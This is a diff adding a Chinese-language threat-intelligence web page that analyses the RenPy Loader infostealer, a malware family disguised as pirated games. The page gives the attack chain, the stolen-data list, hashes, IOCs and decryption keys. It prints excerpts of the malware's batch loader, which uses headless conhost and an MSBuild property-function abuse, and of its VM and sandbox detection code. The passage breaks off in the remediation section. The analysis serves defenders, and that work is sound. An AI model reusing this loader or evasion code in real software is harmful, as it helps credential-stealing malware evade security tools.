@@ -1,0 +1,490 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>RenPy Loader 恶意软件 · 威胁分析与证据报告</title>
+<meta name="description" content="RenPy Loader 信息窃取木马完整技术分析与取证证据：攻击链、危害、IOC、处置建议">
+<style>
+:root{
+  --bg:#0a0e1a; --bg2:#0d1224; --card:#111830; --card2:#0f1528;
+  --line:rgba(255,255,255,.08); --txt:#e8edf7; --dim:#8b94ad;
+  --red:#ff3b5c; --red2:#ff6b81; --gold:#ffc46b; --cyan:#4dd7fe;
+  --green:#4ade80; --purple:#a78bfa;
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Microsoft YaHei",sans-serif;line-height:1.7;overflow-x:hidden}
+body::before{content:'';position:fixed;inset:0;z-index:-1;background:
+  radial-gradient(900px 500px at 85% -10%,rgba(255,59,92,.10),transparent 60%),
+  radial-gradient(700px 400px at -10% 30%,rgba(77,215,254,.07),transparent 60%),
+  radial-gradient(600px 400px at 50% 110%,rgba(167,139,250,.06),transparent 60%)}
+.wrap{max-width:1100px;margin:0 auto;padding:0 24px}
+
+/* ---------- Hero ---------- */
+.hero{min-height:88vh;display:flex;flex-direction:column;justify-content:center;position:relative;padding:80px 0 40px}
+.badge{display:inline-flex;align-items:center;gap:8px;background:rgba(255,59,92,.12);border:1px solid rgba(255,59,92,.35);color:var(--red2);font-size:13px;font-weight:700;letter-spacing:2px;padding:7px 16px;border-radius:999px;margin-bottom:28px;animation:pop .6s ease both}
+.badge .dot{width:8px;height:8px;border-radius:50%;background:var(--red);animation:pulse 1.4s infinite}
+@keyframes pulse{0%,100%{box-shadow:0 0 0 0 rgba(255,59,92,.5)}50%{box-shadow:0 0 0 8px rgba(255,59,92,0)}}
+@keyframes pop{from{opacity:0;transform:translateY(14px)}to{opacity:1;transform:none}}
+h1{font-size:clamp(30px,5vw,54px);font-weight:900;letter-spacing:-.5px;line-height:1.15;margin-bottom:18px}
+h1 .grad{background:linear-gradient(90deg,#ff5c77,#ffc46b);-webkit-background-clip:text;background-clip:text;color:transparent}
+.sub{font-size:clamp(15px,2vw,19px);color:var(--dim);max-width:720px;margin-bottom:36px}
+.stats{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:14px;margin-bottom:44px}
+.stat{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:20px 18px;text-align:center;backdrop-filter:blur(8px);transition:.3s}
+.stat:hover{transform:translateY(-4px);border-color:rgba(255,92,119,.4);box-shadow:0 12px 40px rgba(255,59,92,.12)}
+.stat b{display:block;font-size:26px;font-weight:900;background:linear-gradient(90deg,#ff5c77,#ffc46b);-webkit-background-clip:text;background-clip:text;color:transparent}
+.stat span{font-size:12.5px;color:var(--dim);letter-spacing:.5px}
+.cta{display:flex;gap:14px;flex-wrap:wrap}
+.btn{display:inline-flex;align-items:center;gap:8px;padding:13px 26px;border-radius:12px;font-weight:700;font-size:15px;text-decoration:none;transition:.25s;border:1px solid transparent}
+.btn-red{background:linear-gradient(135deg,#ff3b5c,#ff6b81);color:#fff;box-shadow:0 8px 30px rgba(255,59,92,.35)}
+.btn-red:hover{transform:translateY(-2px);box-shadow:0 12px 40px rgba(255,59,92,.5)}
+.btn-ghost{border-color:var(--line);color:var(--txt);background:rgba(255,255,255,.03)}
+.btn-ghost:hover{border-color:var(--red);color:var(--red2)}
+.scroll-hint{position:absolute;bottom:24px;left:50%;transform:translateX(-50%);color:var(--dim);font-size:12px;letter-spacing:3px;animation:bob 2s infinite}
+@keyframes bob{0%,100%{transform:translate(-50%,0)}50%{transform:translate(-50%,8px)}}
+
+/* ---------- Section ---------- */
+section{padding:72px 0}
+.sec-head{margin-bottom:40px}
+.sec-tag{font-size:12px;letter-spacing:3px;color:var(--red2);font-weight:800;margin-bottom:8px;text-transform:uppercase}
+h2{font-size:clamp(24px,3.5vw,36px);font-weight:900;letter-spacing:-.3px}
+.sec-sub{color:var(--dim);font-size:14.5px;margin-top:10px;max-width:760px}
+
+/* ---------- Chain ---------- */
+.chain{display:grid;gap:0;position:relative}
+.chain-item{display:grid;grid-template-columns:64px 1fr;gap:20px;position:relative;padding-bottom:28px}
+.chain-item:not(:last-child)::before{content:'';position:absolute;left:31px;top:56px;bottom:0;width:2px;background:linear-gradient(180deg,rgba(255,59,92,.4),rgba(255,59,92,.05))}
+.chain-num{width:64px;height:64px;border-radius:18px;display:flex;align-items:center;justify-content:center;font-size:22px;font-weight:900;background:linear-gradient(135deg,rgba(255,59,92,.15),rgba(255,196,107,.1));border:1px solid rgba(255,59,92,.3);color:var(--red2)}
+.chain-body{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px 22px;transition:.3s}
+.chain-body:hover{border-color:rgba(255,59,92,.35);transform:translateX(4px)}
+.chain-body h3{font-size:16px;margin-bottom:6px}
+.chain-body p{font-size:14px;color:var(--dim)}
+.chain-body code{background:rgba(255,255,255,.06);padding:2px 7px;border-radius:6px;font-size:12.5px;color:var(--cyan);font-family:ui-monospace,Consolas,monospace}
+
+/* ---------- Cards ---------- */
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:16px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:24px;transition:.3s;opacity:0;transform:translateY(24px)}
+.card.vis{opacity:1;transform:none}
+.card:hover{border-color:rgba(255,196,107,.35);box-shadow:0 14px 44px rgba(0,0,0,.4)}
+.card .ic{font-size:26px;margin-bottom:12px}
+.card h3{font-size:15.5px;margin-bottom:8px}
+.card p,.card li{font-size:13.5px;color:var(--dim)}
+.card ul{list-style:none}
+.card li{padding:3px 0;padding-left:18px;position:relative}
+.card li::before{content:'▸';position:absolute;left:0;color:var(--red)}
+.tag{display:inline-block;font-size:11px;font-weight:800;letter-spacing:1px;padding:3px 10px;border-radius:999px;margin-bottom:10px}
+.tag-red{background:rgba(255,59,92,.12);color:var(--red2);border:1px solid rgba(255,59,92,.3)}
+.tag-gold{background:rgba(255,196,107,.1);color:var(--gold);border:1px solid rgba(255,196,107,.3)}
+.tag-green{background:rgba(74,222,128,.1);color:var(--green);border:1px solid rgba(74,222,128,.3)}
+.tag-cyan{background:rgba(77,215,254,.1);color:var(--cyan);border:1px solid rgba(77,215,254,.3)}
+.tag-purple{background:rgba(167,139,250,.1);color:var(--purple);border:1px solid rgba(167,139,250,.3)}
+
+/* ---------- Code / Hash ---------- */
+.codebox{background:#0a0e1a;border:1px solid var(--line);border-radius:14px;overflow:hidden;margin:12px 0}
+.codebox .head{display:flex;justify-content:space-between;align-items:center;padding:10px 16px;background:rgba(255,255,255,.03);border-bottom:1px solid var(--line);font-size:12px;color:var(--dim)}
+.codebox pre{padding:16px;overflow:auto;font-size:13px;line-height:1.6;color:#c9d4e8;font-family:ui-monospace,Consolas,monospace}
+.copy-btn{background:rgba(255,255,255,.06);border:1px solid var(--line);color:var(--dim);font-size:11.5px;padding:4px 12px;border-radius:8px;cursor:pointer;transition:.2s}
+.copy-btn:hover{color:var(--txt);border-color:var(--cyan)}
+.hash-grid{display:grid;gap:10px}
+.hash-row{display:flex;align-items:center;gap:12px;background:var(--card2);border:1px solid var(--line);border-radius:12px;padding:12px 16px;font-size:13px;flex-wrap:wrap}
+.hash-row .k{color:var(--dim);min-width:110px;font-weight:700}
+.hash-row code{font-family:ui-monospace,Consolas,monospace;color:var(--cyan);word-break:break-all;flex:1;font-size:12.5px}
+
+/* ---------- Tabs ---------- */
+.tabs{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:20px}
+.tab{padding:9px 20px;border-radius:999px;border:1px solid var(--line);background:transparent;color:var(--dim);font-size:13.5px;font-weight:600;cursor:pointer;transition:.25s}
+.tab.on{background:linear-gradient(135deg,rgba(255,59,92,.15),rgba(255,196,107,.1));color:var(--txt);border-color:rgba(255,59,92,.4)}
+.tab:hover{color:var(--txt)}
+.pane{display:none}
+.pane.on{display:block;animation:fadein .4s ease}
+@keyframes fadein{from{opacity:0}to{opacity:1}}
+
+/* ---------- Table ---------- */
+table{width:100%;border-collapse:collapse;font-size:13.5px;background:var(--card);border:1px solid var(--line);border-radius:14px;overflow:hidden}
+th{background:rgba(255,255,255,.04);padding:12px 16px;text-align:left;font-size:12.5px;letter-spacing:.5px;color:var(--dim)}
+td{padding:11px 16px;border-top:1px solid var(--line);color:var(--txt)}
+td .dim{color:var(--dim);font-size:12.5px}
+tr:hover td{background:rgba(255,255,255,.02)}
+
+/* ---------- Download ---------- */
+.dl-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(280px,1fr));gap:16px}
+.dl-card{background:linear-gradient(160deg,var(--card),var(--card2));border:1px solid var(--line);border-radius:18px;padding:26px;display:flex;flex-direction:column;gap:10px;transition:.3s;opacity:0;transform:translateY(24px)}
+.dl-card.vis{opacity:1;transform:none}
+.dl-card:hover{border-color:rgba(255,196,107,.4);transform:translateY(-4px)}
+.dl-card h3{font-size:16px}
+.dl-card p{font-size:13px;color:var(--dim);flex:1}
+.dl-card .size{font-size:12px;color:var(--gold)}
+.btn-dl{display:inline-flex;align-items:center;justify-content:center;gap:8px;padding:11px 18px;border-radius:11px;background:linear-gradient(135deg,#ff3b5c,#ff6b81);color:#fff;font-weight:700;font-size:14px;text-decoration:none;transition:.25s}
+.btn-dl:hover{transform:translateY(-2px);box-shadow:0 10px 30px rgba(255,59,92,.4)}
+
+/* ---------- Steps ---------- */
+.steps{counter-reset:s;display:grid;gap:10px}
+.step{display:flex;gap:16px;background:var(--card);border:1px solid var(--line);border-radius:14px;padding:14px 18px;font-size:14px}
+.step::before{counter-increment:s;content:counter(s);flex-shrink:0;width:30px;height:30px;border-radius:9px;background:rgba(255,59,92,.12);border:1px solid rgba(255,59,92,.3);color:var(--red2);display:flex;align-items:center;justify-content:center;font-weight:800;font-size:14px}
+.step b{color:var(--txt)}
+
+/* ---------- Footer ---------- */
+footer{border-top:1px solid var(--line);padding:44px 0 60px;text-align:center;color:var(--dim);font-size:13px}
+footer .conf{margin-top:14px;display:inline-block;background:rgba(255,196,107,.06);border:1px solid rgba(255,196,107,.2);padding:10px 22px;border-radius:12px;color:var(--gold);font-size:12.5px}
+
+/* ---------- Reveal ---------- */
+.reveal{opacity:0;transform:translateY(26px);transition:opacity .7s ease,transform .7s ease}
+.reveal.vis{opacity:1;transform:none}
+
+@media(max-width:700px){
+  .hero{min-height:auto;padding:60px 0 30px}
+  .chain-item{grid-template-columns:48px 1fr;gap:14px}
+  .chain-num{width:48px;height:48px;font-size:17px;border-radius:14px}
+  .chain-item:not(:last-child)::before{left:23px}
+}
+</style>
+</head>
+<body>
+
+<!-- ================= HERO ================= -->
+<div class="hero wrap">
+  <div class="badge"><span class="dot"></span> THREAT INTELLIGENCE · 威胁情报分析报告</div>
+  <h1>RenPy Loader <span class="grad">信息窃取木马</span><br>完整攻击链与取证证据</h1>
+  <p class="sub">伪装成"汉化破解版游戏"的多阶段恶意软件框架——从假游戏到窃取你的密码、加密货币钱包与 SSH 密钥，仅需一次点击。本报告展示完整技术分析与全部取证材料。</p>
+  <div class="stats">
+    <div class="stat"><b>718 MB</b><span>恶意安装包体积</span></div>
+    <div class="stat"><b>1,409</b><span>包内文件数</span></div>
+    <div class="stat"><b>692 MB</b><span>注入假文件绕杀软</span></div>
+    <div class="stat"><b>6 层</b><span>动态跳转分发链</span></div>
+    <div class="stat"><b>6+</b><span>仿冒境外网盘品牌</span></div>
+    <div class="stat"><b>3 层</b><span>加密载荷防护</span></div>
+  </div>
+  <div class="cta">
+    <a class="btn btn-red" href="#evidence">查看证据 ↓</a>
+    <a class="btn btn-ghost" href="#download">下载取证包</a>
+  </div>
+  <div class="scroll-hint">向下滚动查看详情</div>
+</div>
+
+<!-- ================= 定性 ================= -->
+<section class="wrap">
+  <div class="sec-head reveal">
+    <div class="sec-tag">Overview · 样本定性</div>
+    <h2>这是什么恶意软件？</h2>
+    <p class="sec-sub">经逆向分析与公开威胁情报交叉验证（Malwarebytes 2026-07 / AhnLab ASEC 报道），本样本归属 <b>RenPy Loader</b> 恶意框架家族——以开源 Ren'Py 游戏引擎打包"盗版游戏"，利用 MSBuild 白利用技术加载加壳 .NET 载荷，最终投递 <b>信息窃取木马（InfoStealer）</b>，并内嵌 SSH 远控组件。</p>
+  </div>
+  <div class="grid">
+    <div class="card reveal"><div class="ic">🎭</div><span class="tag tag-red">伪装</span><h3>游戏诱饵</h3><p>Ren'Py 引擎 + Python 3.9 运行时 + 游戏 UI 资源，冒充"STATE Z 免费下载 v1.0"、"Disney Classic Games Collection" 等（马甲名可任意更换）。</p></div>
+    <div class="card reveal"><div class="ic">🛡️</div><span class="tag tag-gold">反分析</span><h3>反沙箱五连测</h3><p>检测 VirtualBox / VMware / QEMU / Xen / Parallels 全系虚拟机 + 沙箱账户 + 磁盘容量 + 用户画像，判定为分析环境即装死。</p></div>
+    <div class="card reveal"><div class="ic">⚙️</div><span class="tag tag-cyan">白利用</span><h3>MSBuild 加载</h3><p>调用微软签名合法工具 MSBuild.exe 构建恶意 csproj，杀软信任签名程序，代码经属性函数解码执行。</p></div>
+    <div class="card reveal"><div class="ic">💰</div><span class="tag tag-green">窃密</span><h3>信息窃取</h3><p>浏览器密码 / Cookie / 加密钱包 / SSH 私钥 / 会话令牌 / 剪贴板，全量收集回传 C2（EtherHiding 隐藏域名）。</p></div>
+  </div>
+</section>
+
+<!-- ================= 攻击链 ================= -->
+<section class="wrap" style="padding-top:20px">
+  <div class="sec-head reveal">
+    <div class="sec-tag">Attack Chain · 攻击链</div>
+    <h2>六阶段攻击链（已完整逆向）</h2>
+    <p class="sec-sub">从受害者点击链接到最终窃密执行，每一环节均已静态取证确认。</p>
+  </div>
+  <div class="chain">
+    <div class="chain-item reveal"><div class="chain-num">01</div><div class="chain-body"><h3>恶意分发链</h3><p>六层动态跳转：<code>link→generate→share→file→展示页→API</code>，每层随机子域 + 一次性签名，重放即失效，对抗封禁溯源；页面轮换仿冒 6+ 个境外网盘品牌诱导信任。</p></div></div>
+    <div class="chain-item reveal"><div class="chain-num">02</div><div class="chain-body"><h3>浏览器端注入</h3><p>混淆 JS 在浏览器内解压 ZIP、篡改隐藏配置 <code>data/.GEX</code> 的 hash 字段，并注入 <code>libpython.rpmc(324MB) + python_x64.bin(328MB) + python_x86.bin(40MB)</code> 巨型假文件绕杀软体积扫描，重打包交付。</p></div></div>
+    <div class="chain-item reveal"><div class="chain-num">03</div><div class="chain-body"><h3>反沙箱侦察</h3><p>游戏运行时 <code>sys_config</code> 模块检测 VM 注册表/驱动/进程、沙箱账户（<code>wdagutilityaccount/vagrant/sandbox</code>）、磁盘容量、网络连通——真实机才放行。</p></div></div>
+    <div class="chain-item reveal"><div class="chain-num">04</div><div class="chain-body"><h3>双层解密调度</h3><p>XOR 密钥 <code>81034149cd6f48c8821340204f92766e</code> 解密 <code>.GEX</code> 配置 → 密码 <code>sOcdKz9s5O</code> 解密 <code>.RK</code>(11.2MB) → 得到内层 ZIP（伪装 RenciSshNet 项目 + <code>fm6tvjK2k.cmd</code>）。</p></div></div>
+    <div class="chain-item reveal"><div class="chain-num">05</div><div class="chain-body"><h3>MSBuild 白利用</h3><p><code>fm6tvjK2k.cmd</code> 以 <code>conhost.exe --headless</code> 无窗口启动，调用系统 <code>MSBuild.exe</code> 构建 csproj；属性函数（<code>MSBUILDENABLEALLPROPERTYFUNCTIONS=1</code>）将 hex 解码为 <code>287KB 加壳 .NET DLL</code> 与 <code>472KB 加密载荷</code>。</p></div></div>
+    <div class="chain-item reveal"><div class="chain-num">06</div><div class="chain-body"><h3>窃密执行</h3><p>加载 .NET 载荷（内嵌 <code>Renci.SshNet</code> SSH 库）→ 窃取浏览器凭据/钱包/SSH 密钥 → 打包回传 C2；面板分组标识 <code>T_T901_eb15_h5t_54</code>，EtherHiding 技术经 BSC 智能合约动态获取 C2 域名。</p></div></div>
+  </div>
+</section>
+
+<!-- ================= 危害 ================= -->
+<section class="wrap" style="padding-top:20px">
+  <div class="sec-head reveal">
+    <div class="sec-tag">Impact · 设备危害</div>
+    <h2>对设备的具体影响</h2>
+    <p class="sec-sub">四维影响 + 数据窃取清单，按风险等级排序。</p>
+  </div>
+  <div class="grid">
+    <div class="card reveal"><div class="ic">⚙️</div><span class="tag tag-red">进程与资源</span><h3>静默执行</h3><ul><li>conhost --headless 无窗口启动，用户无感知</li><li>游戏假加载界面持续显示（迷惑）</li><li>MSBuild 构建期 CPU 短时高占用</li><li>多进程嵌套：游戏→cmd→conhost→MSBuild→.NET</li></ul></div>
+    <div class="card reveal"><div class="ic">🗂️</div><span class="tag tag-gold">文件系统</span><h3>数据收集</h3><ul><li>临时目录释放内层 ZIP / .cmd / .DLL</li><li>遍历浏览器配置、钱包插件、SSH 密钥目录</li><li>窃取数据压缩打包待上传</li><li>已知样本无显式持久化（依赖手动运行）</li></ul></div>
+    <div class="card reveal"><div class="ic">🌐</div><span class="tag tag-cyan">网络行为</span><h3>C2 通信</h3><ul><li>首次运行即回传统计（get.192169451.com）</li><li>EtherHiding：BSC 合约动态获取 C2 域名</li><li>凭据数据经 HTTPS 外传</li><li>SSH 隧道/反向连接（远控能力）</li></ul></div>
+    <div class="card reveal"><div class="ic">🔑</div><span class="tag tag-purple">账户资产</span><h3>资产损失</h3><ul><li>账号被盗登、被改密、被用于诈骗</li><li>加密钱包密钥泄露 → 资产直接转走</li><li>SSH 私钥泄露 → 服务器/内网沦陷</li><li>社交账号被用于传播恶意链接</li></ul></div>
+  </div>
+
+  <div class="sec-head reveal" style="margin-top:52px">
+    <div class="sec-tag">Stolen Data · 窃取清单</div>
+    <h3 style="font-size:24px">数据窃取目标（家族情报高置信）</h3>
+  </div>
+  <div class="reveal" style="overflow-x:auto">
+  <table>
+    <tr><th>数据类别</th><th>具体内容</th><th>风险</th></tr>
+    <tr><td><b>浏览器凭据</b></td><td>Chrome/Edge/Firefox 密码库、Cookie、自动填充、历史</td><td><span class="tag tag-red">账号沦陷</span></td></tr>
+    <tr><td><b>加密货币钱包</b></td><td>MetaMask/Phantom 等插件密钥与助记词文件</td><td><span class="tag tag-red">资产盗转</span></td></tr>
+    <tr><td><b>SSH 密钥</b></td><td>~/.ssh/ 私钥（id_rsa、id_ed25519）</td><td><span class="tag tag-red">服务器失守</span></td></tr>
+    <tr><td><b>登录会话</b></td><td>各大网站 Cookie/令牌 → 免密登录</td><td><span class="tag tag-gold">身份冒用</span></td></tr>
+    <tr><td><b>即时通讯</b></td><td>Telegram / Discord / Steam 会话令牌</td><td><span class="tag tag-gold">账号劫持</span></td></tr>
+    <tr><td><b>剪贴板</b></td><td>持续监控，加密货币地址替换（转账劫持）</td><td><span class="tag tag-gold">资金损失</span></td></tr>
+    <tr><td><b>系统指纹</b></td><td>硬件信息、用户名、安装软件、外设</td><td><span class="tag tag-cyan">定向画像</span></td></tr>
+  </table>
+  </div>
+</section>
+
+<!-- ================= 证据 ================= -->
+<section class="wrap" id="evidence" style="padding-top:20px">
+  <div class="sec-head reveal">
+    <div class="sec-tag">Evidence · 取证证据</div>
+    <h2>关键证据（点击复制哈希）</h2>
+    <p class="sec-sub">以下均为逆向过程中提取的原始证据。</p>
+  </div>
+  <div class="tabs reveal">
+    <div class="tab on" data-tab="t-hash">文件哈希</div>
+    <div class="tab" data-tab="t-config">解密配置</div>
+    <div class="tab" data-tab="t-cmd">恶意批处理</div>
+    <div class="tab" data-tab="t-code">恶意模块源码</div>
+    <div class="tab" data-tab="t-ioc">IOC 指标</div>
+    <div class="tab" data-tab="t-files">包内结构</div>
+  </div>
+
+  <div class="pane on" id="t-hash">
+    <div class="hash-grid reveal">
+      <div class="hash-row"><span class="k">Setup.exe</span><code>7123e1514b939b165985560057fe3c761440a9fff9783a3b84e861fd2888d4ab</code><button class="copy-btn" onclick="copyT(this)">复制</button></div>
+      <div class="hash-row"><span class="k">.NET DLL 载荷</span><code>42b7ebeec37283ee599cd359a77dce1db257483fcb7d0368680f7e27667b2c4b</code><button class="copy-btn" onclick="copyT(this)">复制</button></div>
+      <div class="hash-row"><span class="k">内层 ZIP</span><code>4f08a47ca76fcd264d59cafc2745f3935162dbc8042f4b83e0feb9f9eaf33769</code><button class="copy-btn" onclick="copyT(this)">复制</button></div>
+      <div class="hash-row"><span class="k">nvdrs.dll</span><code>068b0c02c881a5d8587a24929e30d8c596305543ae6da5f264f8230a2e45d300</code><button class="copy-btn" onclick="copyT(this)">复制</button></div>
+      <div class="hash-row"><span class="k">setup.py</span><code>5a2d8e648e3f4cbdcd32cbd2bb0ba48d10de32fe14042e201a8bb7088cefad79</code><button class="copy-btn" onclick="copyT(this)">复制</button></div>
+      <div class="hash-row"><span class="k">Setup.exe MD5</span><code>0323998e0e85eca5fd90d9f8ecbbd6c2</code><button class="copy-btn" onclick="copyT(this)">复制</button></div>
+    </div>
+    <p style="color:var(--dim);font-size:13px;margin-top:14px">✅ 原包（Disney 马甲，753,128,751 字节）与 API 截断样本（STATE Z 马甲）的 Setup.exe / setup.py 哈希<b style="color:var(--green)">完全一致</b>，确认同一投毒体系。</p>
+  </div>
+
+  <div class="pane" id="t-config">
+    <div class="codebox reveal"><div class="head"><span>data/.GEX · XOR 解密结果（密钥 81034149cd6f48c8821340204f92766e）</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>{
+  "file_nm": "EkEDMM0TadXS.RK",   ← 加密载荷文件
+  "pasw":   "sOcdKz9s5O",          ← 载荷解密密码
+  "exc_fl": "fm6tvjK2k.cmd",       ← 指定执行的恶意批处理
+  "snd_bx": false,
+  "pb_s":   "T_T901_eb15_h5t_54",  ← 攻击者面板分组标识
+  "hash":   "04dfca01e14faa756409560d0b29b9f1f92ea10830b532e9fd22dee2357d5ebe…"
+}</pre></div>
+    <div class="codebox reveal"><div class="head"><span>内层 ZIP 结构（.RK 解密后）</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>RenciSshNet.targets       947,145 B  XML（内嵌 472,130 B hex 加密载荷）
+RenciSshNet.csproj.user   577,921 B  XML（内嵌 287,734 B hex → PE32 .NET DLL 加壳）
+RenciSshNet.Shared.props  153,342 B  XML 伪装
+RenciSshNet.csproj      9,576,322 B  XML 伪装/填充
+fm6tvjK2k.cmd              1,532 B   ← 恶意批处理（MSBuild 白利用）</pre></div>
+  </div>
+
+  <div class="pane" id="t-cmd">
+    <div class="codebox reveal"><div class="head"><span>fm6tvjK2k.cmd · 恶意批处理全文（关键逻辑）</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>@echo off
+chcp 65001 >nul 2>&1
+setlocal DisableDelayedExpansion
+set "_bp=%~f0"
+set "_rl=0"
+if /i "%~1"=="/launched" set "_rl=1"
+... （防重复启动检查）...
+
+set "_ch=%SystemRoot%\System32\conhost.exe"
+if exist "%SystemRoot%\Sysnative\conhost.exe" set "_ch=%SystemRoot%\Sysnative\conhost.exe"
+where conhost.exe >nul 2>&1
+for /f "tokens=3" %%b in ('reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v CurrentBuildNumber') do set "_cbn=%%b"
+if %_cbn% lss 17763 set "_chok=0"
+if "%_chok%"=="1" (
+  endlocal & start "" /b "%_ch%" --headless cmd.exe /c "%_bp%" /launched   ← 无窗口隐藏执行
+) else (
+  endlocal & cmd.exe /c "%_bp%" /launched
+)
+exit /b 0
+
+:_go
+set MSBUILDENABLEALLPROPERTYFUNCTIONS=1      ← 启用 MSBuild 属性函数（可执行 .NET 代码）
+set MSBUILDDISABLENODEREUSE=1
+set "_chfi=%~dp0RenciSshNet.csproj"
+set "_pb=%WINDIR%\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe"
+if not exist "%_pb%" set "_pb=%WINDIR%\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe"
+"%_pb%" "%~dp0RenciSshNet.csproj" /nologo /v:q /nodereuse:false /noconlog &gt;nul 2&gt;&amp;1   ← 白利用加载</pre></div>
+  </div>
+
+  <div class="pane" id="t-code">
+    <div class="codebox reveal"><div class="head"><span>sys_file.py · 反沙箱检测（节选）</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>class FileSystem:
+    _KEYS = [
+        r"SOFTWARE\Oracle\VirtualBox Guest Additions",
+        r"HARDWARE\ACPI\DSDT\VBOX__",
+        r"HARDWARE\ACPI\FADT\VBOX__",
+        r"SYSTEM\ControlSet001\Services\VBoxGuest",
+        r"SOFTWARE\VMware, Inc.\VMware Tools",
+    ]
+    _FILES = [
+        r"C:\WINDOWS\system32\drivers\VBoxMouse.sys",
+        r"C:\WINDOWS\system32\drivers\VBoxGuest.sys",
+    ]
+    # 进程检测：vboxservice vboxtray xenservice qemu-ga
+    #           prl_cc prl_tools vmtoolsd df5serv ...
+    # 沙箱账户检测：wdagutilityaccount / vagrant / sandbox</pre></div>
+    <div class="codebox reveal"><div class="head"><span>sys_spec.py · 硬件检测（节选）</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>class Specs:
+    @staticmethod
+    def check_hard_drive():
+        # PowerShell: Get-PSDrive C | Select-Object Used,Free
+        # 磁盘容量特征 → 沙箱/虚拟机判定
+        ...</pre></div>
+    <div class="codebox reveal"><div class="head"><span>access_internet.py · 网络禁用模块</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>class InternetAccess:
+    @staticmethod
+    def check_basic_ping(amount=4, host='google.com'):
+        return 5, "Internet checks disabled."  # 分析环境返回假信号
+    @staticmethod
+    def check_download_file():
+        return 5, "Internet checks disabled."</pre></div>
+  </div>
+
+  <div class="pane" id="t-ioc">
+    <div class="codebox reveal"><div class="head"><span>IOC · 入侵指标</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>【域名】
+*.hm3rvz4p.store          分发域（link*/generate*/share*/file* 随机子域）
+*.192169475.com           下载/展示域（随机 hex 子域）
+get.192169451.com         API 域
+
+【URL 模式】
+https://{link|generate|share|file}{数字}{hex}.hm3rvz4p.store/?data=...&{6位签名}={8位hex}
+https://get.192169451.com/share/?api=1&t={token}&f={文件名}
+https://{hex}.192169475.com/share/{32hex}?t={6位}&f=...
+https://multimedia.qfile.qq.com/download?...&filename=*_Archive_*.zip
+
+【密钥与标识】
+.GEX XOR 密钥     81034149cd6f48c8821340204f92766e
+.RK 解密密码      sOcdKz9s5O
+恶意批处理        fm6tvjK2k.cmd
+面板分组标识      T_T901_eb15_h5t_54
+
+【行为特征】
+MSBuild.exe 异常构建非标准 csproj
+conhost.exe --headless 启动 cmd
+Ren'Py 游戏目录出现 RenciSshNet.* / *.cmd</pre></div>
+  </div>
+
+  <div class="pane" id="t-files">
+    <div class="codebox reveal"><div class="head"><span>718MB 原包结构 · 1409 文件（关键部分）</span><button class="copy-btn" onclick="copyCode(this)">复制</button></div>
+    <pre>setup.py                         8,944 B   官方 Ren'Py 启动脚本
+Setup.exe                      104,448 B   加壳 PE（疑似加载器）
+renpy/*                         441 个      Ren'Py 引擎源码
+lib/python3.9/*                 870 个      Python 3.9 运行时（含 pyc）
+lib/py3-windows-x86_64/*         10 个      Windows 运行时（python.exe 等）
+lib/py3-windows-x86_64/nvdrs.dll 14,848 B   可疑 NVIDIA DRS 垫片
+data/script_version.txt            854 B    加密
+data/EkEDMM0TadXS.RK          11,256,858 B 加密主载荷（密码 sOcdKz9s5O）
+data/.GEX                          332 B    XOR 加密配置
+data/libxwin32.rpa              143,581 B   Ren'Py 归档
+data/python-packages/sys_config/* 5 个      恶意模块（反沙箱）
+data/gui/*                       ~80 个     游戏 UI 资源（伪装）
+data/cache/*                     4 个       Ren'Py 字节码缓存
+data/python-packages/libpython.rpmc 339,738,624 B ← 注入假文件
+lib/python_x64.bin               343,932,928 B ← 注入假文件
+lib/python_x86.bin                41,943,040 B ← 注入假文件</pre></div>
+  </div>
+</section>
+
+<!-- ================= 下载 ================= -->
+<section class="wrap" id="download" style="padding-top:20px">
+  <div class="sec-head reveal">
+    <div class="sec-tag">Download · 证据下载</div>
+    <h2>取证材料下载</h2>
+    <p class="sec-sub">全部为分析提取的原始证据，供安全研究 / 举报 / 检测规则编写使用。⚠️ 样本含恶意代码，请勿在实机运行。</p>
+  </div>
+  <div class="dl-grid">
+    <div class="dl-card reveal">
+      <h3>📦 最终完整证据包</h3>
+      <p>14 项证据：加壳 .NET DLL、加密载荷、.RK、内层 ZIP、恶意模块源码、Setup.exe、完整文件清单等。</p>
+      <span class="size">ZIP · 6.6 MB</span>
+      <a class="btn-dl" href="evidence_pack.zip" download>下载证据包 ↓</a>
+    </div>
+    <div class="dl-card reveal">
+      <h3>📄 设备影响分析报告</h3>
+      <p>面向受害者/管理层的正式报告：行为链、四维影响、窃取清单、9 步处置建议、置信度说明。</p>
+      <span class="size">Markdown · 9.8 KB</span>
+      <a class="btn-dl" href="device_impact_report.md" download>下载报告 ↓</a>
+    </div>
+    <div class="dl-card reveal">
+      <h3>🔬 完整取证报告</h3>
+      <p>技术全案：六层分发链逆向、混淆 JS 还原、攻击链、IOC、举报渠道清单。</p>
+      <span class="size">Markdown · 8.8 KB</span>
+      <a class="btn-dl" href="full_forensic_report.md" download>下载报告 ↓</a>
+    </div>
+  </div>
+</section>
+
+<!-- ================= 处置 ================= -->
+<section class="wrap" style="padding-top:20px">
+  <div class="sec-head reveal">
+    <div class="sec-tag">Remediation · 应急处置</div>
+    <h2>已感染设备 · 9 步处置</h2>
+  </div>
+  <div class="steps reveal">
